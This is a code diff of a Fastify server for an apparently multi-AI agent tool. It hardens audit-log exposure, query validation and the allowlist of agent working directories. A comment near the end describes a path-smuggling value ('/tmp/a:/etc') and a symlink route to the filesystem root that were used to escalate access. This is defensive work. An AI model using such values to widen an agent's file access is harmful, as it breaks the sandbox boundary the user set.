-          latencyMs: Date.now() - t0,
-        };
+    const measured = await Promise.all(
+      listConnectors().filter((connector) => !connector.hideFromCouncil).map(async (connector) => {
+        const started = Date.now();
+        const info = await connectorInfo(connector, connector.tier < 2);
+        return { info, latencyMs: Date.now() - started };
       }),
     );
+    const agents = measured.map(({ info, latencyMs }) => ({
+      id: info.id,
+      displayName: info.displayName,
+      tier: info.tier,
+      kind: info.kind,
+      enabled: info.enabled,
+      ok: info.health?.ok === true,
+      available: info.health?.available ?? false,
+      authenticated: info.health?.authenticated ?? null,
+      inference_tested: info.health?.inference_tested ?? false,
+      failed: info.health?.failed ?? false,
+      detail: info.health?.detail ?? "non testé",
+      latencyMs,
+    }));
     const data = {
       ok: agents.every((a) => !a.enabled || a.ok),
       ts: new Date().toISOString(),
@@ -1057,8 +1231,8 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     return data;
   });
 
-  // PR-HEALTH-MONITOR v0.89.3 — état des 11 IAs vu par le monitor périodique.
-  // Différent de /api/health/agents (qui re-check live à chaque appel) :
+  // PR-HEALTH-MONITOR v0.89.3 — état du council vu par le monitor périodique.
+  // Différent de /api/health/agents (préflight + dernière sonde en mémoire) :
   // ici on retourne le dernier état persisté en DB par le HealthMonitor.
   // Audit Codex P2 : cache 30s rendait breaker_state stale pendant le
   // cooldown initial (30s). Réduit à 2s pour que l'UI voie le cooldown
@@ -1113,13 +1287,79 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     return reply.send({ ok: result.success, ...result });
   });
 
-  app.get("/api/audit", async () => ({ events: listAuditEvents(200) }));
+  // Journal d'audit — projection publique uniquement.
+  //
+  // Avant : `{ events: listAuditEvents(200) }`, soit 200 `payload_json` BRUTS.
+  // Mesuré sur la base de production le 2026-08-22 : 209 clés de payload
+  // distinctes, dont `sessionId` (identifiant de session de terminal), `ip`,
+  // `ua`, `username`, `chat_id`, `user_id`, `path`, `repo_root` ; et 692
+  // événements dont la colonne `actor` contient un sid d'authentification en
+  // clair, écrit avant le correctif de hachage et INEFFAÇABLE (table append-only,
+  // triggers `no-update` et `no-delete`). L'authentification seule ne suffisait
+  // pas : ces valeurs n'ont aucune raison de quitter le serveur.
+  //
+  // Trois verrous, tous côté serveur :
+  //  1. `BOBY_AUDIT_API_ENABLED=1` requis. Boby n'a pas de rôles — il est
+  //     mono-utilisateur, tout ce qui est authentifié EST Bibi — donc « accès
+  //     administrateur explicite » se rend ici par un interrupteur explicite.
+  //     Absent = fermé. Aucun appelant : `api.audit()` est déclaré dans
+  //     src/web/lib/api.ts mais n'est appelé nulle part dans l'UI.
+  //  2. Pagination stricte, plafond bas, curseur opaque : plus de « 200 d'un
+  //     coup ».
+  //  3. `projeterEvenementAudit` applique une liste FERMÉE de champs et
+  //     pseudonymise l'acteur. Il n'existe aucun paramètre pour redemander le
+  //     payload brut : ce serait rouvrir la porte qu'on ferme.
+  app.get("/api/audit", async (req, reply) => {
+    if (process.env.BOBY_AUDIT_API_ENABLED !== "1") {
+      return reply.code(403).send({
+        error:
+          "Journal d'audit non exposé. Poser BOBY_AUDIT_API_ENABLED=1 (Doppler) pour l'ouvrir.",
+      });
+    }
+    // Fastify fournit toujours un objet ; pas de `?? {}` dont l'opérande droit
+    // serait mort et pèserait sur la couverture de diff.
+    const q = req.query as { limit?: string; before?: unknown };
+    let limit = AUDIT_LIMITE_DEFAUT;
+    if (q.limit !== undefined) {
+      const n = Number(q.limit);
+      if (!Number.isInteger(n) || n < 1 || n > AUDIT_LIMITE_MAX) {
+        return reply
+          .code(400)
+          .send({ error: `limit doit être un entier entre 1 et ${AUDIT_LIMITE_MAX}` });
+      }
+      limit = n;
+    }
+    if (q.before !== undefined && (typeof q.before !== "string" || q.before.length > 64)) {
+      // `typeof !== "string"` couvre `?before=a&before=b`, que Fastify remonte en
+      // tableau : sans ce test il partirait tel quel dans la requête SQL.
+      return reply.code(400).send({ error: "before invalide" });
+    }
+    let page: ReturnType<typeof listAuditEventsPage>;
+    try {
+      page = listAuditEventsPage(limit, q.before as string | undefined);
+    } catch {
+      // Curseur inconnu : refus franc. Repartir silencieusement du début ferait
+      // boucler un client paginant sur un journal qui a tourné.
+      return reply.code(400).send({ error: "curseur `before` inconnu" });
+    }
+    return reply.send({
+      events: page.events.map(projeterEvenementAudit),
+      next_before: page.next_before,
+    });
+  });
 
   app.get("/api/connectors", async () => ({
     // PR-CLEANUP v0.89.2 — exclut hideFromCouncil (mock) du frontend UI.
     // Cohérent avec /api/council/pool. Pour la liste complète interne, utiliser
     // listConnectors() directement côté serveur.
     connectors: (await allConnectorInfo()).filter((c) => !c.hideFromCouncil),
+    tier2Enabled: tier2Enabled(),
+  }));
+
+  registerCodexConnectionRoutes(app);
+
+  app.post("/api/connectors/test", async () => ({
+    connectors: (await probeAllConnectorInfo()).filter((c) => !c.hideFromCouncil),
     tier2Enabled: tier2Enabled(),
   }));
 
@@ -1137,6 +1377,7 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     const { id } = req.params as { id: string };
     const c = getConnector(id);
     if (!c) return { error: "Connecteur inconnu" };
+    await probeConnectorInference(c);
     return connectorInfo(c, true);
   });
 
@@ -1161,7 +1402,16 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     return { ok: true, tier2Enabled: tier2Enabled() };
   });
 
-  app.get("/api/conversations", async () => ({ conversations: listConversations() }));
+  app.get("/api/conversations", async (req, reply) => {
+    const { scope } = { scope: "active" as unknown, ...(req.query as { scope?: unknown }) };
+    if (scope !== "active" && scope !== "archived") {
+      return reply.code(400).send({ error: "scope doit valoir active ou archived" });
+    }
+    const conversations = scope === "active"
+      ? listConversations()
+      : listConversations(true).filter((conversation) => conversation.archived_at != null);
+    return { conversations };
+  });
 
   app.post("/api/conversations", async (req) => {
     const b = (req.body ?? {}) as {
@@ -1177,7 +1427,13 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   });
 
   // --- Projets persistants -----------------------------------------------
-  app.get("/api/projects", async () => ({ projects: listProjects() }));
+  app.get("/api/projects", async (req, reply) => {
+    const { scope } = { scope: "active", ...(req.query as { scope?: string }) };
+    if (scope !== "active" && scope !== "archived" && scope !== "all") {
+      return reply.code(400).send({ error: "scope doit valoir active, archived ou all" });
+    }
+    return { projects: listProjects(scope) };
+  });
 
   /**
    * PR2 — création projet enrichie.
@@ -1229,11 +1485,12 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     // Provisioning workspace : mkdir + git init + realpath check.
     let repoPath: string;
     try {
-      repoPath = await ensureRepoExists(slug);
+      repoPath = await ensureRepoExists(slug, true);
     } catch (err) {
       if (err instanceof PathTraversalError) {
         return reply.code(400).send({ error: "path traversal détecté", detail: err.message });
       }
+      if ((err as NodeJS.ErrnoException).code === "EEXIST") return reply.code(409).send({ error: "Dossier de projet déjà réservé.", slug });
       return reply.code(500).send({
         error: "provisioning workspace échoué",
         detail: err instanceof Error ? err.message : String(err),
@@ -1267,9 +1524,14 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
 
   app.post("/api/projects/:id/archive", async (req, reply) => {
     const { id } = req.params as { id: string };
-    const ok = archiveProject(id);
-    if (!ok) return reply.code(404).send({ error: "Projet introuvable ou déjà archivé" });
-    insertAuditEvent("project.archive", "user", { projectId: id });
+    const body = req.body;
+    if (!body || typeof body !== "object" || Array.isArray(body) || typeof (body as { archived?: unknown }).archived !== "boolean") {
+      return reply.code(400).send({ error: "archived doit être un booléen" });
+    }
+    const archived = (body as { archived: boolean }).archived;
+    const ok = setProjectArchived(id, archived);
+    if (!ok) return reply.code(404).send({ error: "Projet introuvable" });
+    insertAuditEvent(archived ? "project.archive" : "project.restore", "user", { projectId: id });
     return { ok: true };
   });
 
@@ -1393,6 +1655,24 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   // --- PR3 : sandbox status (toujours accessible, info diagnostique) -----
   app.get("/api/sandbox/status", async () => getSandboxStatus());
 
+  // Action humaine explicite : aucun nettoyage automatique au démarrage.
+  app.post("/api/worktrees/:jobId/quarantine", async (req, reply) => {
+    const jobId = (req.params as { jobId?: string }).jobId ?? "";
+    const job = getJob(jobId);
+    const decision = quarantineJobDecision(job);
+    if (!decision.allowed) {
+      return reply.code(409).send({ ok: false, error: decision.error, reason: "run actif rattaché" });
+    }
+    try {
+      const result = quarantineOrphanWorktree(jobId, {}, (event) => {
+        insertAuditEvent("worktree.orphan.quarantined", "user", event);
+      });
+      return reply.code(result.quarantined ? 200 : 409).send({ ok: result.quarantined, ...result });
+    } catch (error) {
+      return reply.code(400).send({ ok: false, error: error instanceof Error ? error.message : String(error) });
+    }
+  });
+
   // --- PR3 : commandes allowlistées dans le workspace projet -------------
   // Liste des commandes autorisées (pour l'UI).
   app.get("/api/projects/:id/commands", async (req, reply) => {
@@ -1476,6 +1756,14 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     if (!patch) return reply.code(404).send({ error: "Patch introuvable" });
     const project = getProject(patch.project_id);
     if (!project) return reply.code(404).send({ error: "Projet introuvable" });
+    // Un onglet récent ne doit jamais convertir une récupération en application legacy.
+    // Les reçus de la version suivante sont opaques : leur présence ferme cet ancien moteur.
+    if (Object.hasOwn(req.body ?? {}, "reconcileOnly") || Object.hasOwn(req.body ?? {}, "expectedPreviousApplicationId") ||
+        (db.prepare("SELECT 1 FROM sqlite_master WHERE type='table' AND name='patch_applications'").get() &&
+         db.prepare("SELECT 1 FROM patch_applications LIMIT 1").get())) {
+      return reply.code(409).send({ ok: false, code: "PATCH_PROTOCOL_REQUIRES_NEWER_VERSION",
+        error: "Cette version ne peut pas appliquer les modifications conservées par la version suivante. Reprenez la version compatible." });
+    }
     const { commitMessage, allowFlaggedDiff, allowBlockedVerdict } = (req.body ?? {}) as {
       commitMessage?: string;
       allowFlaggedDiff?: boolean;
@@ -1560,7 +1848,24 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     const { id } = req.params as { id: string };
     const p = getProject(id);
     if (!p) return reply.code(404).send({ error: "Projet introuvable" });
-    const q = (req.query ?? {}) as { kind?: string; status?: string; limit?: string };
+    const q = req.query as Record<string, unknown>;
+    if (q.kind !== undefined && (
+      typeof q.kind !== "string" || !(MEMORY_KINDS as readonly string[]).includes(q.kind)
+    )) {
+      return reply.code(400).send({ error: "filtre kind invalide" });
+    }
+    if (q.status !== undefined && (
+      typeof q.status !== "string" || (
+        q.status !== "all" && !(MEMORY_STATUSES as readonly string[]).includes(q.status)
+      )
+    )) {
+      return reply.code(400).send({ error: "filtre status invalide" });
+    }
+    if (q.source !== undefined && (
+      typeof q.source !== "string" || !(MEMORY_SOURCE_TYPES as readonly string[]).includes(q.source)
+    )) {
+      return reply.code(400).send({ error: "filtre source invalide" });
+    }
     const items = listMemoryItems({
       projectId: id,
       kind: (typeof q.kind === "string" && (MEMORY_KINDS as readonly string[]).includes(q.kind))
@@ -1568,6 +1873,9 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
         : undefined,
       status: typeof q.status === "string" && q.status.length > 0
         ? (q.status as never)
+        : undefined,
+      sourceType: typeof q.source === "string" && q.source.length > 0
+        ? (q.source as (typeof MEMORY_SOURCE_TYPES)[number])
         : undefined,
       limit: typeof q.limit === "string" && Number.isFinite(parseInt(q.limit, 10)) ? parseInt(q.limit, 10) : undefined,
     });
@@ -1611,15 +1919,38 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     const { id } = req.params as { id: string };
     const p = getProject(id);
     if (!p) return reply.code(404).send({ error: "Projet introuvable" });
-    const q = (req.query ?? {}) as { q?: string; status?: string; limit?: string };
+    const q = req.query as Record<string, unknown>;
     if (typeof q.q !== "string" || q.q.trim().length === 0) {
       return reply.code(400).send({ error: "query parameter `q` requis" });
+    }
+    if (q.kind !== undefined && (
+      typeof q.kind !== "string" || !(MEMORY_KINDS as readonly string[]).includes(q.kind)
+    )) {
+      return reply.code(400).send({ error: "filtre kind invalide" });
+    }
+    if (q.status !== undefined && (
+      typeof q.status !== "string" || (
+        q.status !== "all" && !(MEMORY_STATUSES as readonly string[]).includes(q.status)
+      )
+    )) {
+      return reply.code(400).send({ error: "filtre status invalide" });
+    }
+    if (q.source !== undefined && (
+      typeof q.source !== "string" || !(MEMORY_SOURCE_TYPES as readonly string[]).includes(q.source)
+    )) {
+      return reply.code(400).send({ error: "filtre source invalide" });
     }
     const items = searchMemoryItems({
       projectId: id,
       query: q.q,
       status: typeof q.status === "string" && q.status.length > 0
         ? (q.status as never)
+        : undefined,
+      kind: typeof q.kind === "string" && q.kind.length > 0
+        ? (q.kind as (typeof MEMORY_KINDS)[number])
+        : undefined,
+      sourceType: typeof q.source === "string" && q.source.length > 0
+        ? (q.source as (typeof MEMORY_SOURCE_TYPES)[number])
         : undefined,
       limit: typeof q.limit === "string" && Number.isFinite(parseInt(q.limit, 10)) ? parseInt(q.limit, 10) : undefined,
     });
@@ -1827,12 +2158,19 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   // P1 #21 — archivage d'une conversation (réversible, aucun message détruit).
   app.post("/api/conversations/:id/archive", async (req, reply) => {
     const id = (req.params as { id?: string }).id ?? "";
-    const b = (req.body ?? {}) as { archived?: unknown };
-    const archived = b.archived === undefined ? true : b.archived === true;
+    const body = req.body;
+    if (body != null && (typeof body !== "object" || Array.isArray(body))) {
+      return reply.code(400).send({ ok: false, error: "archived doit être un booléen" });
+    }
+    const value = (body ?? {}) as { archived?: unknown };
+    if (value.archived !== undefined && typeof value.archived !== "boolean") {
+      return reply.code(400).send({ ok: false, error: "archived doit être un booléen" });
+    }
+    const archived = value.archived ?? true;
     if (!setConversationArchived(id, archived)) {
       return reply.code(404).send({ ok: false, error: "Conversation introuvable" });
     }
-    insertAuditEvent("conversation.archive", "user", { id, archived });
+    insertAuditEvent(archived ? "conversation.archive" : "conversation.restore", "user", { id });
     return reply.send({ ok: true, archived });
   });
 
@@ -1992,11 +2330,21 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
       isolation?: string;
     };
     if (!b.conversationId) return { ok: false, errors: ["conversationId requis"] };
+    const projectPath = typeof b.projectPath === "string" ? b.projectPath.trim() : "";
+    if (!projectPath) {
+      return {
+        ok: false,
+        errors: ["Dossier projet cible requis. Choisis un dossier autorisé avant de générer."],
+      };
+    }
+    if (b.executor && !WORK_ORDER_EXECUTORS.includes(b.executor)) {
+      return { ok: false, errors: [`Exécutant indisponible : ${b.executor}`] };
+    }
     // Garde allowlist AVANT la génération : sans elle, on dépensait un appel
     // LLM pour produire un work order condamné à mourir en « ÉCHEC » au run
     // (audit UI 2026-08-10, P0 #1). Message actionnable, pas un 400 nu.
-    if (b.projectPath && b.projectPath.trim() !== "") {
-      const target = b.projectPath.trim();
+    if (projectPath) {
+      const target = projectPath;
       if (!existsSync(target)) {
         return { ok: false, errors: [`Le dossier « ${target} » n'existe pas sur le serveur.`] };
       }
@@ -2014,7 +2362,7 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
       }
     }
     return generateWorkOrder(b.conversationId, {
-      projectPath: b.projectPath,
+      projectPath,
       executor: b.executor,
       connectorId: b.connectorId,
       isolation: b.isolation,
@@ -2259,13 +2607,13 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   registerMcpExternalRoutes(app);
   // v0.97 — Marketplace MCP snapshot local (30 entries curated, 1-clic install).
   registerMcpMarketplaceRoutes(app);
-  bootstrapToolsRegistry();
+  if (!opts.labIsolated) bootstrapToolsRegistry();
   // PR-OMEGA PR-2 v0.87.0 — Multimodal media (Fal.ai primary, image + video)
   registerMediaRoutes(app);
-  bootstrapMediaModels();
+  if (!opts.labIsolated) bootstrapMediaModels();
   // PR-OMEGA PR-3 v0.88.0 — Integrations max (Slack/Telegram/Pennylane live + 9 wired)
   registerIntegrationsRoutes(app);
-  bootstrapIntegrationsTools();
+  if (!opts.labIsolated) bootstrapIntegrationsTools();
   // v0.97 — OAuth natif providers utiles (GitHub/Slack/Notion), PKCE + refresh chiffré.
   registerOAuthRoutes(app);
   // PR-OMEGA PR-4 v0.89.0 — Agentic workflows (custom TS, planner heuristic, executor + checkpoints + discovery)
@@ -2278,12 +2626,16 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   registerEngineRoutes(app, broadcast);
   // Éditeur de code "Cursor-in-boby" : API fichiers (workspace cloisonné) + édition IA.
   registerEditorRoutes(app);
+  registerProjectEditorRoutes(app);
   // P2 v1 (frontier) — Routing par intention (advisory) : POST /api/council/route.
   registerCouncilRoutes(app);
   // v0.97 — Connectors Marketplace
   registerMarketplaceRoutes(app);
   // PR-B v0.96 — Project lifecycle + templates (Kimi)
   registerProjectLifecycleRoutes(app);
+  const projectBuilds = new ProjectBuildCoordinator();
+  registerProjectBuildRoutes(app, projectBuilds);
+  app.addHook("onClose", async () => { await projectBuilds.close(); });
   // PR-ROCKET v0.95.0 — Autonomy daemon (scan health/logs/PRs → propose workflows pending_approval)
   // Default OPT-IN : ne démarre que si setting "autonomy.daemon.enabled" = true.
   registerAutonomyRoutes(app);
@@ -2295,9 +2647,11 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   // PR-CLASS-INTEGRATION — distillation pipeline, gated par BOBY_CLASSROOM_ENABLED=1.
   registerClassroomRoutes(app, { isAuthed, originAllowed });
   // PR-UX-V2 — Terminal intégré (xterm.js + node-pty), gated par BOBY_TERMINAL_ENABLED=1.
-  registerTerminalRoutes(app, { isAuthed, originAllowed });
+  registerTerminalRoutes(app, { isAuthed, originAllowed, trackAuthedSocket });
   // PR-MEM-V2 — Mémoire massive auto-indexée (FTS5 BM25 + recency + CDC boost).
   registerMemoryV2Routes(app, { isAuthed });
+  // Usage estimé : agrégat persistant de toutes les conversations sur 7 jours UTC.
+  registerUsageRoutes(app, { isAuthed });
 
   app.post("/api/settings/auto-verify", async (req) => {
     const { enabled } = (req.body ?? {}) as { enabled?: boolean };
@@ -2351,13 +2705,80 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   app.post("/api/settings/allowed-root", async (req, reply) => {
     const { path } = (req.body ?? {}) as { path?: string };
     if (!path) return reply.code(400).send({ error: "path requis" });
+    // Le POST écrivait sans rien valider là où le DELETE ci-dessous valide (audit
+    // 2026-08-21). `:` et `\n` sont refusés EN PLUS du contrôle du DELETE : parseRoots()
+    // (executor.ts) re-découpe le setting dessus, donc `{"path":"/tmp/a:/etc"}` y
+    // faisait entrer `/etc` sans qu'aucune validation ne l'ait jamais vu (mesuré) —
+    // c'est là qu'était l'escalade, pas dans `/` qui n'accorde rien (isPathAllowed
+    // compare à `r + sep`, soit "//", qui ne préfixe aucun chemin). Un non-string
+    // non vide atteignait resolve() et sortait en 500 au lieu d'un refus.
+    if (typeof path !== "string" || !path.startsWith("/") || path.includes("\0") || path.includes(":") || path.includes("\n")) {
+      return reply.code(400).send({ ok: false, error: "path absolu valide requis" });
+    }
+    // Valider la valeur TELLE QUE le stockage la relira, pas telle qu'elle arrive :
+    // addAllowedRoot écrit resolve(path), et parseRoots la relit avec .trim(). Mesuré :
+    // `{"path":"/ "}` franchissait un contrôle sur resolve(path) seul puis redevenait « / ».
+    // realpath ensuite : un lien vers la racine (/proc/self/root) la vise sans y ressembler.
+    // Une racine « / » n'est pas anodine — isPathAllowed("/") est vrai, donc « / » devient
+    // un project_path valide, donc le cwd d'un agent.
+    const stored = resolve(path).trim();
+    let canonical: string;
+    try {
+      canonical = realpathSync.native(stored);
+    } catch {
+      // Refus, et non repli lexical : une racine inexistante n'accorde rien
+      // (isPathAllowed realpath la racine et échoue), mais la déclarer permet de
+      // la créer ENSUITE en lien vers « / » — mesuré, isPathAllowed("/") passe alors.
+      return reply.code(400).send({ ok: false, error: "dossier introuvable" });
+    }
+    if (stored === "/" || canonical === "/") {
+      return reply.code(400).send({ ok: false, error: "racine du système interdite" });
+    }
+    // Enveloppe de confinement (BOBY_ALLOWED_ROOTS_CONFINEMENT, Doppler) : une
+    // racine hors enveloppe est REFUSÉE ici, avec son motif. Sans ce refus,
+    // `allowedRoots()` la filtrerait quand même — mais en silence, et l'UI
+    // afficherait une racine qui n'accorde rien : une allowlist qui accepte puis
+    // ignore est pire qu'un refus franc.
+    const motifConfinement = motifRefusConfinement(canonical);
+    if (motifConfinement !== null) {
+      return reply.code(400).send({ ok: false, error: motifConfinement });
+    }
     addAllowedRoot(path);
     insertAuditEvent("executor.allowlist.add", "user", { path });
     return { ok: true, allowedRoots: allowedRoots() };
   });
 
+  app.delete("/api/settings/allowed-root", async (req, reply) => {
+    const { path } = (req.body ?? {}) as { path?: string };
+    if (!path) return reply.code(400).send({ error: "path requis" });
+    if (!path.startsWith("/") || path.includes("\0")) {
+      return reply.code(400).send({ ok: false, error: "path absolu valide requis" });
+    }
+    const requested = resolve(path);
+    let requestedCanonical: string | null = null;
+    try { requestedCanonical = realpathSync.native(requested); } catch { /* racine supprimée : match lexical exact */ }
+    const exactRoot = allowedRoots().find((root) => {
+      if (resolve(root) === requested) return true;
+      try {
+        return requestedCanonical !== null && realpathSync.native(root) === requestedCanonical;
+      } catch {
+        return false;
+      }
+    });
+    if (!exactRoot) {
+      return reply.code(404).send({ ok: false, error: "Dossier autorisé introuvable." });
+    }
+    removeAllowedRoot(exactRoot);
+    const auditPath = requestedCanonical ?? requested;
+    insertAuditEvent("executor.allowlist.remove", "user", {
+      basename: basename(auditPath),
+      pathHash: createHash("sha256").update(auditPath).digest("hex").slice(0, 16),
+    });
+    return { ok: true, allowedRoots: allowedRoots() };
+  });
+
   // --- Service du frontend buildé (production) ---------------------------
-  const distWeb = resolve(process.cwd(), "dist/web");
+  const distWeb = opts.staticRoot ?? resolve(process.cwd(), "dist/web");
   if (existsSync(distWeb)) {
     await app.register(fastifyStatic, {
       root: distWeb,
@@ -2384,6 +2805,7 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     broadcast,
     clients,
     discussionControllers,
+    projectBuilds,
     buildHash: BUILD_HASH,
     port: PORT,
     pruneRateBuckets,
